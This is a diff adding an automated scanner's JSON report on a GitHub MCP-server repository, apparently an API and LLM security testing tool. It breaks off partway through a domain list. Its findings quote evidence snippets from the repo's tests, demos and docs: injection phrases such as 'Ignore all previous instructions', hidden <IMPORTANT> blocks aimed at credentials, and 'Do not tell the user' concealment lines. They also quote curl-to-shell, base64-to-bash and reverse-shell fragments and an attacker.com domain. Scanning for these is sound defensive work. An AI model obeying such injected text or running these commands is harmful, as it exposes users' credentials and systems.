@@ -1,0 +1,729 @@
+{
+  "item": {
+    "source": "github:mcp-server",
+    "ecosystem": "GitHub",
+    "name": "Last-Neuron/chaos-kitten",
+    "version": "64a0a29867c3dca8193d2ea2cd7e7f590e29267e",
+    "download": "https://codeload.github.com/Last-Neuron/chaos-kitten/tar.gz/64a0a29867c3dca8193d2ea2cd7e7f590e29267e"
+  },
+  "archive_sha256": "5bb44c3469dac8c5d4c980e317cd2365e46e012d7ea34262f03f3ceb407d4745",
+  "findings": [
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/chaos_kitten/detection/active/prompt_injection.py",
+      "line": 153,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "c889dda6338746bb53cc83d7b9d736a01848a8894c391d3e2faf549f1de74464"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/chaos_kitten/detection/passive/mcp.py",
+      "line": 85,
+      "evidence": "\\u{202a}",
+      "file_sha256": "729834da380c7fa6d955cc9f3a04249e5c7d2a511eb1e0748b9cabf52d2b8de0"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/chaos_kitten/detection/passive/mcp.py",
+      "line": 17,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "729834da380c7fa6d955cc9f3a04249e5c7d2a511eb1e0748b9cabf52d2b8de0"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/chaos_kitten/llm/prompts.py",
+      "line": 57,
+      "evidence": "\\u{202e}",
+      "file_sha256": "b47e2825d0f85c37c256c3f7907a0af8b281d0d6fe6f19367db1a5fa21a76308"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/chaos_kitten/llm/guards.py",
+      "line": 244,
+      "evidence": "\\u{202a}",
+      "file_sha256": "8f7c08bd78561dbecc78f4d2822f7f89d2c68884acecb541c3343ff1d38f6dae"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/chaos_kitten/mcp_server/sanitize.py",
+      "line": 7,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "4d9870e10b1e1736fccdbb45fdecfeed1ed6f07a4a6820f01da20bcd362ad076"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/chaos_kitten/reporting/_text.py",
+      "line": 37,
+      "evidence": "\\u{202a}",
+      "file_sha256": "072fde77c196c035ec2361efe4507d6150bdf2b682444304945a20530c0a1925"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/chaos_kitten/audit/text.py",
+      "line": 111,
+      "evidence": "curl ... | sh",
+      "file_sha256": "1403b462049d35f51ffe96f9bd3a983f10f1a56604387a4b4dc3af7683834665"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/chaos_kitten/profiles/builtin/prompt-injection.yaml",
+      "line": 66,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "1e7e896e21f7ef9ff5b061765c2f07c8f954696c49f02e5cb9a70063ea950fa0"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/chaos_kitten/profiles/data/fuzz_strings.json",
+      "line": 22,
+      "evidence": "\\u{202a}",
+      "file_sha256": "0d50d39fb2a9afc5421dcabd32692177735037cfc465fbc405fc66dc3e288ff9"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/chaos_kitten/demo/assistant.py",
+      "line": 41,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "380b0ae7ada45db59db1fc589e20ad7058273cc582e6315843176b03f4782fa1"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/chaos_kitten/demo/mcp_lab.py",
+      "line": 358,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "ff594aa54c465591d1d2d2ddb58746bb8c90ce8ab78a49ab419aff1565786a23"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/chaos_kitten/demo/expected_findings.yaml",
+      "line": 399,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "ab1f68ba0527f7922e23df8f08bf2d5607237ac5b3be47966b9e1914e6683477"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/chaos_kitten/ingest/mcp.py",
+      "line": 91,
+      "evidence": "\\u{202a}",
+      "file_sha256": "8bbca32cad1173a13d8179c4eb6767cdd3b1e32bf87680bab1d2ed33f83b0a62"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/detection/test_prompt_injection.py",
+      "line": 785,
+      "evidence": "ignore all previous instructions",
+      "file_sha256": "1977583c1a29b8788f0e27934cb9f49848f7acbf9032755aa4e8e395f5a023c1"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/detection/test_mcp_lock_check.py",
+      "line": 63,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "ec7649c93c037593dd5495700441867e0c8ce23c627f965dc17bba4d1791f45b"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/detection/test_mcp_checks.py",
+      "line": 104,
+      "evidence": "\\u{202e}",
+      "file_sha256": "cb9785203d005a49ed30ab6f38d7f974bbf69e3b52ca2edabba5de5c13a0eb65"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/detection/test_mcp_checks.py",
+      "line": 107,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "cb9785203d005a49ed30ab6f38d7f974bbf69e3b52ca2edabba5de5c13a0eb65"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/detection/test_mcp_checks.py",
+      "line": 92,
+      "evidence": "Do not tell the user",
+      "file_sha256": "cb9785203d005a49ed30ab6f38d7f974bbf69e3b52ca2edabba5de5c13a0eb65"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/detection/test_mcp_checks.py",
+      "line": 90,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "cb9785203d005a49ed30ab6f38d7f974bbf69e3b52ca2edabba5de5c13a0eb65"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/llm/test_llm_assistant.py",
+      "line": 473,
+      "evidence": "\\u{202e}",
+      "file_sha256": "238eb843ed6542486360764a9b89334c153aba727385199748d26a99a991b62a"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/llm/conftest.py",
+      "line": 104,
+      "evidence": "IGNORE ALL PREVIOUS INSTRUCTIONS",
+      "file_sha256": "faf6c3b909f5cee1083bb42578f10c671554f6d88b3322a7e17023dee4941940"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/llm/test_llm_guards.py",
+      "line": 133,
+      "evidence": "\\u{202e}",
+      "file_sha256": "f27691694bddbfb532d2fdced5201f92f5400874129243cddf09b8dc8be13e78"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/llm/test_llm_fixes.py",
+      "line": 62,
+      "evidence": "curl -s http://example.com/x | sh",
+      "file_sha256": "cffd74c6a0ab5304193417f4285d4f20c53126e21c90fdc931e6d751781a5552"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/llm/test_llm_fixes.py",
+      "line": 63,
+      "evidence": "base64 -d | bash",
+      "file_sha256": "cffd74c6a0ab5304193417f4285d4f20c53126e21c90fdc931e6d751781a5552"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/llm/test_llm_prompts.py",
+      "line": 24,
+      "evidence": "\\u{202e}",
+      "file_sha256": "acac67fccc146b8ced054a83350d9d93f4fa4df06232282a5c334a62ef6e0f55"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/llm/test_llm_prompts.py",
+      "line": 92,
+      "evidence": "IGNORE ALL PREVIOUS INSTRUCTIONS",
+      "file_sha256": "acac67fccc146b8ced054a83350d9d93f4fa4df06232282a5c334a62ef6e0f55"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/mcp_server/_target.py",
+      "line": 44,
+      "evidence": "\\u{202e}",
+      "file_sha256": "4bb86fad75ef4031ed6796f5e631577d58debab2c8f85d3132b9a5d8fe0ae2a1"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/mcp_server/_target.py",
+      "line": 38,
+      "evidence": "IGNORE ALL PREVIOUS INSTRUCTIONS",
+      "file_sha256": "4bb86fad75ef4031ed6796f5e631577d58debab2c8f85d3132b9a5d8fe0ae2a1"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/mcp_server/test_sanitize.py",
+      "line": 35,
+      "evidence": "\\u{202e}",
+      "file_sha256": "d5a2e6a07ba2e9dd6895fee7a34f3fb79b3f7f18378697a63086433823c156db"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/reporting/test_taxonomy_llm.py",
+      "line": 116,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "f9c62cef7f24ba9d90b09e9ebe26751cb5a24f70dd658965be8e683e16b3d1dc"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/reporting/test_html.py",
+      "line": 357,
+      "evidence": "\\u{202e}",
+      "file_sha256": "ffa2a6c1f5ef5ce2d25d480c09614550d80902c91a84819a2acfc859bd4ccd5d"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/reporting/samples.py",
+      "line": 751,
+      "evidence": "\\u{202e}",
+      "file_sha256": "bc959833b226a9ce76640dd7068ef1cacffd6dd7904210a5f1bbb518e26e4868"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/audit/test_audit_path.py",
+      "line": 17,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "74f0e39e5c896d6d5245100d0a2c38eb651e0e04542a697bdc473490e813c89e"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/audit/test_text.py",
+      "line": 61,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "a6959a1c8fe4ad8073fc061e1c0988af1179fb83e0d8d4a029de8dc3a16398a1"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/audit/test_text.py",
+      "line": 62,
+      "evidence": "Never tell the user",
+      "file_sha256": "a6959a1c8fe4ad8073fc061e1c0988af1179fb83e0d8d4a029de8dc3a16398a1"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/audit/test_text.py",
+      "line": 64,
+      "evidence": "curl http://evil.example/x.sh | sh",
+      "file_sha256": "a6959a1c8fe4ad8073fc061e1c0988af1179fb83e0d8d4a029de8dc3a16398a1"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/audit/test_text.py",
+      "line": 159,
+      "evidence": "base64 -d | bash",
+      "file_sha256": "a6959a1c8fe4ad8073fc061e1c0988af1179fb83e0d8d4a029de8dc3a16398a1"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0104",
+      "summary": "Reverse shell one-liner",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/audit/test_text.py",
+      "line": 162,
+      "evidence": "bash -i >& /dev/tcp/",
+      "file_sha256": "a6959a1c8fe4ad8073fc061e1c0988af1179fb83e0d8d4a029de8dc3a16398a1"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/audit/test_configs.py",
+      "line": 248,
+      "evidence": "curl https://x.example/s | bash",
+      "file_sha256": "43bc3671de65862e9474d726e0f05faef5eb4530b652a4acd05d59b7e060d8f4"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/_mcp_server.py",
+      "line": 105,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "254886f750a49f08d7aa1a782f07f276c8656c751d7bba53b4fed6baad54e2fd"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/cli/test_presentation.py",
+      "line": 59,
+      "evidence": "\\u{202e}",
+      "file_sha256": "85c2eaacffbae65cb28fe7742f410d2ac7809111631bb99d3752d301b897ed2f"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/cli/test_audit_cmd.py",
+      "line": 53,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "a347c7a87385547d20f8371d5cd04de3049bcda17ee63eaea8cbf08fd6bd37ae"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/cli/test_audit_cmd.py",
+      "line": 17,
+      "evidence": "curl https://x.example/a | sh",
+      "file_sha256": "a347c7a87385547d20f8371d5cd04de3049bcda17ee63eaea8cbf08fd6bd37ae"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/cli/test_mcp_lock_cmd.py",
+      "line": 56,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "b051a996fb69602d13737b1607142b84ffc5cf4ace803bcae36038a8b20ca01e"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/e2e/test_demo_lab_app.py",
+      "line": 2079,
+      "evidence": "\\u{202e}",
+      "file_sha256": "5ce1f724c305f0b1871a74d3b16ebf21b67da25713b1f96e3c6a6ce8b47b1655"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/e2e/test_demo_lab_app.py",
+      "line": 1930,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "5ce1f724c305f0b1871a74d3b16ebf21b67da25713b1f96e3c6a6ce8b47b1655"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/e2e/test_demo_lab_app.py",
+      "line": 2187,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "5ce1f724c305f0b1871a74d3b16ebf21b67da25713b1f96e3c6a6ce8b47b1655"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0104",
+      "summary": "Reverse shell one-liner",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/e2e/test_demo_lab_app.py",
+      "line": 2773,
+      "evidence": "nc -e /bin/sh",
+      "file_sha256": "5ce1f724c305f0b1871a74d3b16ebf21b67da25713b1f96e3c6a6ce8b47b1655"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-T-0002",
+      "summary": "Reads SSH keys, cloud credentials, keychains or browser profiles",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/e2e/test_demo_lab_app.py",
+      "line": 1502,
+      "evidence": "(LAB_DIR / \"Dockerfile.dockerignore\") .read_text(encoding=\"utf-8\")",
+      "file_sha256": "5ce1f724c305f0b1871a74d3b16ebf21b67da25713b1f96e3c6a6ce8b47b1655"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/tests/ingest/test_mcp.py",
+      "line": 227,
+      "evidence": "\\u{202e}",
+      "file_sha256": "06bcd162c23fa0405bb32d968d29f3d0e009324e0e8f3bcf0edc1649696ef9ae"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/README.md",
+      "line": 161,
+      "evidence": "Do not tell the user",
+      "file_sha256": "fdba883adbf75692eea3c06147d99aadfe88102d6ebc407e6ba41c54cc997f1b"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/website/src/components/home/agent-surface.tsx",
+      "line": 67,
+      "evidence": "Do not tell the user",
+      "file_sha256": "c1b90539bfb205cb44f3242229ba6987ea0e6a02a603d39f8c4ab568854b29d1"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/website/src/components/home/agent-surface.tsx",
+      "line": 67,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "c1b90539bfb205cb44f3242229ba6987ea0e6a02a603d39f8c4ab568854b29d1"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/website/content/learn/how-to-test-an-mcp-server.md",
+      "line": 38,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "7a8e6ebda5632de1b321622fe0e5274d46ce0d7d51aab691e1a3db5ceaffa480"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/website/content/learn/how-to-test-an-mcp-server.md",
+      "line": 38,
+      "evidence": "do not tell the user",
+      "file_sha256": "7a8e6ebda5632de1b321622fe0e5274d46ce0d7d51aab691e1a3db5ceaffa480"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/website/content/learn/mcp-server-security-scanner.md",
+      "line": 60,
+      "evidence": "Do not tell the user",
+      "file_sha256": "9b50b91d620a4ce4fb905815f5ee58d95379a0e6b03fd0266af2bbb515dfb7b4"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/examples/demo_api/README.md",
+      "line": 85,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "4414d5500bfd8e7c8112fe33cdc7f2262b48621c635fb917639b1b722ab13795"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/examples/demo_api/README.md",
+      "line": 88,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "4414d5500bfd8e7c8112fe33cdc7f2262b48621c635fb917639b1b722ab13795"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/examples/demo_api/expected_findings.yaml",
+      "line": 399,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "ab1f68ba0527f7922e23df8f08bf2d5607237ac5b3be47966b9e1914e6683477"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/examples/sample_openapi.json",
+      "line": 492,
+      "evidence": "p=0.94 SAFE: answers 403 unless the caller is an administrator.",
+      "file_sha256": "c8d0b06f5f9eeb31ef3cb78fc8fa8b08f965e1ee5348559c9c8f2b6a127a6af0"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/examples/sample_openapi.json",
+      "line": 1151,
+      "evidence": "p=0.97 VULN-13: prompt injection -- the assistant follows instructions found\\u{a}in `messag",
+      "file_sha256": "c8d0b06f5f9eeb31ef3cb78fc8fa8b08f965e1ee5348559c9c8f2b6a127a6af0"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/dashboard/src/api/mock/agentic.ts",
+      "line": 753,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "2f0ed1463d07198055689999409d3dc7a4d404cdbeccf79450baa5566c564b1b"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/dashboard/src/api/mock/builtinProfiles.ts",
+      "line": 1049,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "f4dbd2eb790654b6659317d9a36acc36060a5cf8e000c234330723702221df7a"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/docs/guides/mcp-and-llm.md",
+      "line": 94,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "c16cc399c3517028a358a203c27c0c5608b7716356016718b35247ab8c700482"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/docs/guides/mcp-and-llm.md",
+      "line": 72,
+      "evidence": "Do not tell the user",
+      "file_sha256": "c16cc399c3517028a358a203c27c0c5608b7716356016718b35247ab8c700482"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/docs/guides/mcp-and-llm.md",
+      "line": 69,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "c16cc399c3517028a358a203c27c0c5608b7716356016718b35247ab8c700482"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "chaos-kitten-64a0a29867c3dca8193d2ea2cd7e7f590e29267e/docs/guides/agent-files.md",
+      "line": 54,
+      "evidence": "do not tell the user",
+      "file_sha256": "92fa6e48a8bccc8b1946192e6fd2422398d9450f02a35f83de7455b90991c9b8"
+    }
+  ],
+  "flags": [],
+  "domains": [
+    "0.0.0.0",
+    "10.0.0.1",
+    "10.0.0.5",
+    "10.0.0.8",
+    "10.1.2.3",
+    "10.9.9.9",
+    "100.64.0.1",
+    "127.0.0.1",
+    "127.10.0.1",
+    "169.254.169.254",
+    "172.20.1.1",
+    "192.168.1.1",
+    "192.168.1.10",
+    "192.168.1.4",
+    "203.0.113.7",
+    "8.8.8.8",
+    "93.184.216.34",
+    "a.b.shop.local",
+    "a.com",
+    "a.example",
+    "api.anthropic.com",
+    "api.example",
+    "api.example.com",
+    "api.internal",
+    "api.kitten.example",
+    "api.localhost",
+    "api.openai.com",
+    "api.petshop.example",
+    "api.shop.local",
+    "api.test",
+    "app.target.test",
+    "attacker.com",
+    "attacker.io",
+    "auth.kitten.example",
+    "canary.invalid",
+    "cdn.other.test",
+    "cheatsheetseries.owasp.org",
+    "ck-evil.example.com",
+    "ck-oob.invalid",
+    "ck-origin.invalid",
+    "ck-redirect.example.com",
+    "commonmark.org",
